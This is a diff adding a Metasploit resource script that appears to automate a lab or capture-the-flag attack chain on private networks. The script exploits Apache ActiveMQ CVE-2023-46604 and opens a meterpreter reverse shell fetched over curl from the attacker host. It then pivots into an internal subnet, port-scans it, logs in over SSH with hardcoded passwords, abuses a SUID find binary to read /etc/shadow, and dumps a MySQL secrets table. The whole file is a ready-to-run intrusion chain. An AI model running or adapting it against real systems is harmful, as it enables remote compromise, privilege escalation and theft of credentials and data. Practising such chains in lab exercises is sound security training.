@@ -1,0 +1,55 @@
+spool /tmp/tp6.log
+echo ===== MISSION_1_EXPLOIT_ACTIVEMQ_CVE_2023_46604 =====
+use exploit/multi/misc/apache_activemq_rce_cve_2023_46604
+set RHOSTS 172.23.0.10
+set RPORT 61616
+set target 1
+set SRVHOST 172.23.0.2
+set SRVPORT 8080
+set FETCH_COMMAND CURL
+set FETCH_WRITABLE_DIR /tmp
+set FETCH_SRVHOST 172.23.0.2
+set FETCH_SRVPORT 8888
+set payload cmd/linux/http/x64/meterpreter/reverse_tcp
+set LHOST 172.23.0.2
+set LPORT 4444
+exploit -j -z
+sleep 35
+sessions -l
+echo ===== QUI_SUIS_JE_meterpreter =====
+sessions -C getuid -i 1
+sessions -C sysinfo -i 1
+echo ===== MISSION_2_ROUTE_PIVOT_172.24.0.0 =====
+route add 172.24.0.0/24 1
+route print
+echo ===== MISSION_2_SCAN_INTERNE =====
+use auxiliary/scanner/portscan/tcp
+set RHOSTS 172.24.0.3 172.24.0.4 172.24.0.5 172.24.0.6
+set PORTS 22,80,3306,8080
+set THREADS 8
+run
+echo ===== MISSION_3_SSH_LOGIN_jump =====
+use auxiliary/scanner/ssh/ssh_login
+set RHOSTS 172.24.0.3
+set USERNAME jump
+set PASSWORD jump3r!
+set STOP_ON_SUCCESS true
+run
+sleep 5
+sessions -l
+echo ===== MISSION_3_QUI_MACHINE_SUID =====
+sessions -c "id; hostname; echo ---SUID---; find / -perm -4000 -type f 2>/dev/null" -i 2
+echo ===== MISSION_4_ESCALADE_find_SUID_root_shadow =====
+sessions -c "find /etc/hostname -exec /bin/sh -p -c 'id; echo ---SHADOW---; head -n 3 /etc/shadow' ';'" -i 2
+echo ===== MISSION_5_FLAG_SERVICE_172.24.0.6_8080 =====
+sessions -c "exec 3<>/dev/tcp/172.24.0.6/8080; cat <&3" -i 2
+echo ===== MISSION_4b_MYSQL_corpdb_secrets =====
+use auxiliary/admin/mysql/mysql_sql
+set RHOSTS 172.24.0.5
+set USERNAME root
+set PASSWORD int3rnal
+set SQL select * from corpdb.secrets
+run
+echo ===== FIN =====
+spool off
+exit -y
